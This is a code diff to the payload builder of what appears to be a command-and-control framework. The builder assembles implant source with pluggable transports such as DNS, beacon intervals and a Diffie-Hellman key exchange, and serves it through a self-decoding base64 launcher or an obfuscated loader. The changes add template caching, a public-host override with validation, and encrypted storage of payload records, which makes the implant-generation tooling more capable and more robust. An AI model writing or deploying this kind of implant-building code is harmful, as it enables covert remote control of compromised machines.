@@ -4,6 +4,7 @@ import base64
 import hashlib
 import json
 import os
+import re
 import secrets
 import urllib.parse
 import time
@@ -13,6 +14,7 @@ from pathlib import Path
 from .code_delivery import CodeDeliveryPipeline
 from .crypto import derive_key
 from .file_store import new_id, now_iso
+from .at_rest import write_encrypted_json
 from .config_envelope import new_config_key, pack_config, packed_init, split_key
 from .config_runtime import RUNTIME_CONFIG_SOURCE
 from .implant_transports import get_transport_source
@@ -38,6 +40,7 @@ class PayloadError(Exception):
 
 
 class PayloadBuilder:
+    _TEMPLATE_CACHE: dict[str, tuple[tuple[int, int, int], str]] = {}
     def __init__(self, runtime):
         self.runtime = runtime
         self.store = runtime.store
@@ -45,11 +48,23 @@ class PayloadBuilder:
 
     def _template(self, protocol: str) -> str:
         root = Path(__file__).resolve().parent
-        crypto_source = (root / "crypto.py").read_text(encoding="utf-8")
-        runtime_source = (root / "implant_runtime.py").read_text(encoding="utf-8")
+        crypto_path = root / "crypto.py"
+        runtime_path = root / "implant_runtime.py"
         transport_source = get_transport_source(protocol)
+        signature = (
+            crypto_path.stat().st_mtime_ns,
+            runtime_path.stat().st_mtime_ns,
+            hash(transport_source),
+        )
+        cached = self._TEMPLATE_CACHE.get(protocol)
+        if cached and cached[0] == signature:
+            return cached[1]
+        crypto_source = crypto_path.read_text(encoding="utf-8")
+        runtime_source = runtime_path.read_text(encoding="utf-8")
         runtime_source = runtime_source.replace("# __TRANSPORT_CODE__", transport_source)
-        return crypto_source + "\n\n" + RUNTIME_CONFIG_SOURCE + "\n\n" + runtime_source
+        result = crypto_source + "\n\n" + RUNTIME_CONFIG_SOURCE + "\n\n" + runtime_source
+        self._TEMPLATE_CACHE[protocol] = (signature, result)
+        return result
 
     @staticmethod
     def _random_name() -> str:
@@ -124,6 +139,7 @@ class PayloadBuilder:
         listener_id: str,
         name: str = "单阶段载荷",
         public_url: str | None = None,
+        public_host_override: str | None = None,
         fast_interval: float = 5.0,
         slow_interval: float = 30.0,
         finish_delay: float = 5.0,
@@ -141,21 +157,38 @@ class PayloadBuilder:
             if listener.get("status") in {"failed", "stopped"}:
                 raise PayloadError(f"listener is {listener.get('status')}")
         payload_id = new_id("pl_")
-        token = token or secrets.token_urlsafe(24)
+        if token:
+            token = str(token)
+        else:
+            token = secrets.token_urlsafe(24)
+            while token in self.runtime.active_payloads:
+                token = secrets.token_urlsafe(24)
         beacon_id = beacon_id or new_id("beacon_")
-        dh_private = secrets.randbelow(_DH_PRIME - 3) + 2
-        dh_server_public = pow(_DH_GENERATOR, dh_private, _DH_PRIME)
         bind_host = str(listener.get("host") or "")
         public_host = str(listener.get("public_host") or bind_host)
-        loopbacks = {"127.0.0.1", "localhost", "::1"}
-        if public_host in loopbacks and bind_host not in loopbacks | {"0.0.0.0", "::", ""}:
-            public_host = bind_host
+        override_host = str(public_host_override or "").strip()
+        if override_host:
+            if not re.fullmatch(r"[A-Za-z0-9._:\[\]-]{1,253}", override_host):
+                raise PayloadError("public_host must be an IP address or domain name")
+            public_host = override_host
+        public_base = (public_url or self.runtime.data_plane.base_url).rstrip("/")
+        parsed_public = urllib.parse.urlsplit(public_base)
+        if (
+            parsed_public.scheme not in {"http", "https"}
+            or not parsed_public.hostname
+            or not re.fullmatch(r"https?://[A-Za-z0-9._:\[\]-]+(?::[0-9]{1,5})?(?:/[A-Za-z0-9._~%/-]*)?", public_base)
+        ):
+            raise PayloadError("public_url must be a safe http/https URL")
+        dh_private = secrets.randbelow(_DH_PRIME - 3) + 2
+        dh_server_public = pow(_DH_GENERATOR, dh_private, _DH_PRIME)
         port = int(listener["port"])
         protocol = listener["protocol"]
         listener_options = listener.get("options") or {}
         dns_domain = str(listener_options.get("dns_domain") or listener.get("dns_domain") or "")
         dns_resolver = str(listener_options.get("dns_resolver") or "")
         dns_resolver_port = int(listener_options.get("dns_resolver_port") or 53)
+        if override_host and str(protocol).lower() == "dns" and not re.fullmatch(r"[0-9.]+", override_host):
+            dns_domain = override_host
         fast_interval = max(1.0, min(float(fast_interval), 600.0))
         slow_interval = max(fast_interval, min(float(slow_interval), 3600.0))
         finish_delay = max(0.0, min(float(finish_delay), 300.0))
@@ -213,10 +246,6 @@ class PayloadBuilder:
         source = self._template(protocol).replace("CONFIG = __CONFIG_JSON__", config_init)
         prepared = self.pipeline.prepare(source, "payload", ref=payload_id, filename=f"<payload:{payload_id}>")
         source = prepared.source
-        public_base = (public_url or self.runtime.data_plane.base_url).rstrip("/")
-        parsed_public = urllib.parse.urlsplit(public_base)
-        if parsed_public.scheme not in {"http", "https"} or not parsed_public.hostname or any(char in public_base for char in "\r\n\"'`;"):
-            raise PayloadError("public_url must be a safe http/https URL")
         download_url = f"{public_base}/p/{token}"
         # The public download is a self-decoding compressed/base64 launcher,
         # not the raw implant source. Transport traffic remains AEAD-sealed.
@@ -286,17 +315,8 @@ class PayloadBuilder:
         except OSError:
             pass
         path = directory / f"{token}.json"
-        tmp = path.with_suffix(".tmp")
-        tmp.write_text(json.dumps({"record": record, "source": source}, ensure_ascii=False), encoding="utf-8")
-        try:
-            tmp.chmod(0o600)
-        except OSError:
-            pass
-        tmp.replace(path)
-        try:
-            path.chmod(0o600)
-        except OSError:
-            pass
+        data_dir = getattr(getattr(self.runtime, "settings", None), "data_dir", None)
+        write_encrypted_json(path, data_dir, {"record": record, "source": source})
 
     def _short_loader(self, url: str, obfuscated: bool = False) -> str:
         if not obfuscated:
